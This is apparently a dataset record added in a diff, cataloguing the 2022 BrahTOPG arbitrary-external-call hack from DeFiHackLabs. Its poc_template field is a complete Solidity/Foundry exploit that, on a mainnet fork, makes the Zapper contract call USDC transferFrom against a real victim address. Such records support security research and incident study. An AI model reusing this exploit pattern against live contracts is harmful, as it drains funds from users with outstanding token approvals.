@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221109_brahtopg",
+  "slug": "brahtopg_arbitraryextern",
+  "vuln_type": "Arbitrary External Call Vulnerability",
+  "protocol_name": "BrahTOPG",
+  "attack_date": "2022-11-09",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BrahTOPG - Arbitrary External Call Vulnerability - Lost: $89k - Lost: $89k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// attacker tx: https://etherscan.io/tx/0xeaef2831d4d6bca04e4e9035613be637ae3b0034977673c1c2f10903926f29c0\n// offcial post-mortem: https://medium.com/neptune-mutual/decoding-brahma-brahtopg-smart-contract-vulnerability-7b7c364b79d8\n\ninterface Zapper {\n    struct ZapData {\n        address requiredToken;\n        uint256 amountIn;\n        uint256 minAmountOut;\n        address allowanceTarget;\n        address swapTarget;\n        bytes callData;\n    }\n\n    function zapIn(\n        ZapData calldata zapCall\n    ) external;\n}\n\ncontract ContractTest is Test {\n    Zapper zappper = Zapper(0xD248B30A3207A766d318C7A87F5Cf334A439446D);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    IERC20 FRAX = IERC20(0x853d955aCEf822Db058eb8505911ED77F175b99e);\n    Uni_Router_V2 Router = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n    address victimAddress = 0xA19789f57D0E0225a82EEFF0FeCb9f3776f276a3;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 15_933_794);\n    }\n\n    function testExploit() public {\n        address(WETH).call{value: 1e15}(\"\");\n        WETHToFRAX();\n        uint256 balance = USDC.balanceOf(victimAddress);\n        uint256 allowance = USDC.allowance(victimAddress, address(zappper));\n        uint256 amount = balance;\n        if (balance > allowance) {\n            amount = allowance;\n        }\n        bytes memory data =\n            abi.encodeWithSignature(\"transferFrom(address,address,uint256)\", victimAddress, address(this), amount);\n        Zapper.ZapData memory zapData = Zapper.ZapData({\n            requiredToken: address(this),\n            amountIn: 1,\n            minAmountOut: 0,\n            allowanceTarget: address(this),\n            swapTarget: address(USDC),\n            callData: data\n        });\n        zappper.zapIn(zapData);\n\n        emit log_named_decimal_uint(\"[End] Attacker USDC balance after exploit\", USDC.balanceOf(address(this)), 6);\n    }\n\n    function WETHToFRAX() internal {\n        WETH.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(WETH);\n        path[1] = address(FRAX);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WETH.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool) {\n        return true;\n    }\n\n    function balanceOf(\n        address account\n    ) external view returns (uint256) {\n        return 1;\n    }\n\n    function approve(address spender, uint256 amount) external returns (bool) {\n        FRAX.transfer(address(zappper), 10);\n        return true;\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-11/BrahTOPG_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$89k"
+  }
+}
